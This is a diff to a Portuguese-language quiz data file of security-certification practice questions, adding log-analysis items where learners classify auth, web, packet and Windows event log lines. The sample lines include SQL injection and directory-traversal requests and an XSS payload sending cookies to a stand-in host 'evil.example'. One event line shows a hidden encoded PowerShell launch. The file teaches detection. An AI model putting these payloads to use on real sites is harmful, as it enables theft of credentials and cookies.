@@ -2,6 +2,7 @@
    Questões práticas (PBQ), no espírito das questões de desempenho das provas:
    - t: 'ord' → colocar os itens na ordem certa (items já está na ordem correta; o simulado embaralha);
    - t: 'cat' → classificar cada item numa categoria (items: [texto, índice da categoria em cats]);
+   - mono: true (em 'cat') → os itens são linhas de log, mostradas em fonte de código;
    - t: 'fw'  → preencher uma tabela de regras de firewall: cols = [[título, opções]], rows = finalidade de
                 cada regra (na ordem), items = para cada regra, o índice da opção certa em cada coluna.
    l: lição de referência; s: passo da lição que ensina (1 = primeiro). */
@@ -88,5 +89,23 @@ window.PBQ = [
     cols: [['Ação', ['Permitir', 'Negar']], ['Origem', ['Qualquer', '10.0.10.0/24', '10.0.0.53', '10.0.0.25']], ['Porta', ['Qualquer', 'TCP 443', 'UDP e TCP 53', 'TCP 25']]],
     rows: ['Navegação dos funcionários', 'Consultas DNS', 'Envio de e-mail', 'Todo o resto'],
     items: [[0, 1, 1], [0, 2, 2], [0, 3, 3], [1, 0, 0]],
-    e: 'Cada serviço é liberado só para quem precisa dele. Os PCs não precisam de uma regra própria contra o SMTP: como nada libera a porta 25 para eles, a negação implícita da última regra já barra o spam do malware.' }
+    e: 'Cada serviço é liberado só para quem precisa dele. Os PCs não precisam de uma regra própria contra o SMTP: como nada libera a porta 25 para eles, a negação implícita da última regra já barra o spam do malware.' },
+
+  /* Análise de logs (CySA+): cada item é uma linha de log. */
+  { l: 'analise', s: 3, t: 'cat', mono: true, q: 'Trecho do <code>/var/log/auth.log</code> do servidor web. Classifique cada linha.',
+    cats: ['Atividade normal', 'Tentativa de força bruta', 'Login suspeito: o ataque deu certo'],
+    items: [['sshd: Failed password for root from 45.12.8.77 port 51234 ssh2', 1], ['sshd: Failed password for invalid user admin from 45.12.8.77 port 51240 ssh2', 1], ['sshd: Accepted publickey for ti.carlos from 10.0.50.12 port 40122 ssh2', 0], ['sshd: Accepted password for deploy from 45.12.8.77 port 52011 ssh2', 2], ['sudo: ti.carlos : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/apt update', 0]],
+    e: 'O IP externo 45.12.8.77 erra senhas em sequência, inclusive para um usuário que nem existe: força bruta. A linha mais grave é o “Accepted password” para deploy vindo do MESMO IP: o ataque acertou uma senha. Os acessos do ti.carlos vêm da rede interna, com chave, e são rotina.' },
+  { l: 'analise', s: 3, t: 'cat', mono: true, q: 'Linhas do log de acesso do site da loja. Classifique cada requisição.',
+    cats: ['Acesso normal', 'SQL injection', 'Directory traversal', 'XSS'],
+    items: [['GET /produtos?id=42 HTTP/1.1" 200', 0], ['GET /produtos?id=42+UNION+SELECT+usuario,senha+FROM+clientes HTTP/1.1" 403', 1], ["GET /produtos?id=1'+OR+'1'='1 HTTP/1.1\" 403", 1], ['GET /download?arquivo=../../../etc/passwd HTTP/1.1" 403', 2], ['GET /busca?q=<script>fetch("//evil.example/?c="+document.cookie)</script> HTTP/1.1" 403', 3], ['POST /login HTTP/1.1" 302', 0]],
+    e: 'UNION SELECT e OR \'1\'=\'1 tentam mudar a consulta SQL; ../ tenta sair da pasta permitida; &lt;script&gt; tenta rodar código no navegador de quem abrir a busca. O código 403 no fim mostra que o WAF barrou: o grep por esses padrões e pelo código de resposta é o primeiro passo da análise.' },
+  { l: 'analise', s: 5, t: 'cat', mono: true, q: 'Resumo da captura de pacotes do PC do RH. Classifique o que cada linha indica.',
+    cats: ['Tráfego normal', 'Beaconing para C2', 'Túnel DNS', 'Exfiltração de dados'],
+    items: [['HTTPS → 203.0.113.50 às 10:00:00, 10:01:00, 10:02:01, 10:03:00 (pacotes pequenos e iguais)', 1], ['DNS: 6a3f9c1be20d47aa91c0.sync-cdn.exemplo, f02b77ce1a9d5e3b8c41.sync-cdn.exemplo', 2], ['POST de 48 MB para 198.51.100.23 às 03:12, fora do expediente', 3], ['DNS: www.gov.br, login.microsoftonline.com', 0], ['HTTPS → site do banco no horário de trabalho, tamanhos variados', 0]],
+    e: 'Contato em intervalo regular, com pacotes do mesmo tamanho, é o malware “batendo ponto” no servidor de comando (beaconing). Subdomínios longos e aleatórios sob um mesmo domínio escondem dados no nome (túnel DNS). Um envio grande, para fora e de madrugada, é sinal de exfiltração.' },
+  { l: 'analise', s: 2, t: 'cat', mono: true, q: 'Eventos do Windows coletados pelo SIEM. Associe cada um ao que ele registra.',
+    cats: ['Falha de logon', 'Logon com sucesso', 'Processo criado', 'Serviço instalado', 'Conta bloqueada'],
+    items: [['08:22  EventID=4625  Conta=ana.souza  Origem=PC-RH-04', 0], ['08:31  EventID=4624  Conta=adm.rh  Origem=PC-RH-04', 1], ['08:33  EventID=4688  WINWORD.EXE → powershell.exe -nop -w hidden -enc JABj…', 2], ['08:34  EventID=7045  Serviço “UpdSvc” instalado', 3], ['08:40  EventID=4740  Conta=bruno.lima', 4]],
+    e: '4625 é falha de logon e 4624, sucesso; 4688 registra a criação de processo (aqui, o Word abrindo um PowerShell escondido e codificado); 7045 é serviço novo instalado, um jeito comum de persistência; 4740 é conta bloqueada por excesso de tentativas. Lidos em sequência, contam o ataque inteiro.' }
 ];
